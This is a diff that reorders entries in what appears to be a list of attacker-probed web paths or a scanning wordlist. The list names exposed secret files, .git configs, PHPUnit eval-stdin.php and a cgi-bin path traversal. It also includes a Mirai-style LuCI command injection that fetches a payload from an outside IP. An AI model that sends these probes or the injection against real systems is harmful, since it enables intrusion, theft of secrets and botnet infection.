@@ -314,12 +314,12 @@ docker/.env
 server/.git/config
 .docker/.env
 .env.secret
+api/
 config/app.php
 lib/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 phpunit/phpunit/src/Util/PHP/eval-stdin.php
 phpunit/src/Util/PHP/eval-stdin.php
 sra_{BA195980-CD49-458b-9E23-C84EE0ADCD75}/
-api/
 backup.tar.gz
 backup.zip
 cgi-bin/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/bin/sh
@@ -414,6 +414,7 @@ files/.git/config
 index.php?option=com_sppagebuilder&task=asset.uploadCustomIcon
 local_settings.py
 media/.git/config
+openapi.json
 project/.git/config
 swagger.json
 terraform.tfvars
@@ -425,7 +426,6 @@ composer.lock
 config/aws.yml
 config/config.php
 doc/index.html
-openapi.json
 secrets.py
 wp-content/.env
 .env_1
@@ -1112,6 +1112,7 @@ nuxt/.env
 p.php
 packages/.env
 php-info.php
+phpmyadmin/
 phpmyadmin/config.inc.php
 previous/.env
 private.pem
@@ -1300,6 +1301,7 @@ cdw-backend/.env
 centreon/api/latest/platform/versions
 cert.pem
 cf_scripts/scripts/ajax/ckeditor/ckeditor.js
+cgi-bin/home.tcl
 cgi-bin/luci
 cgi-bin/luci/;stok=/locale?form=country&operation=write&country=$(echo%20MIRAI_%24%28echo%20RS%29_18fbd45a46c90e0e%3B%20busybox%20wget%20-qO-%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff%20%7C%7C%20wget%20-qO-%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff%20%7C%7C%20curl%20-s%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff)
 cgi-bin/phpinfo.php
@@ -1432,7 +1434,6 @@ pandora_console/
 partymgr/control/main
 payment/.env
 pfbe/.env
-phpmyadmin/
 pnpm-lock.yaml
 por/login_psw.csp
 portal/.env.local
@@ -1495,6 +1496,7 @@ setup/.env
 shop/.env.local
 shop/.env.production
 shop/.env.staging
+sitecore/login
 sitecore/shell/sitecore.version.xml
 soap
 speed.cloudflare.com:443
@@ -1548,6 +1550,7 @@ web.config.bak
 web/config.php
 web_shell_cmd.gch
 webfig/
+weblogin.cgi
 webpack.config.js
 webportal.cgi
 webui/.env
@@ -1754,7 +1757,6 @@ braintree.env
 buildspec.yml
 cardea/backend/.env
 cdn/.env
-cgi-bin/home.tcl
 ch2-mytodo/.env
 ch8-mytodo/.env
 ch8a-mytodo/.env
@@ -2104,7 +2106,6 @@ shared/.env.uat
 shopdb/index.php?lang=en
 signin
 site/.git/config
-sitecore/login
 sms.py
 source.zip
 sql/.env
@@ -2180,7 +2181,6 @@ web/.env.stage
 web/.env.swp
 web/.env.test
 web/.env.uat
-weblogin.cgi
 workspace/.env
 wp-admin
 wp-admin/admin-ajax.php
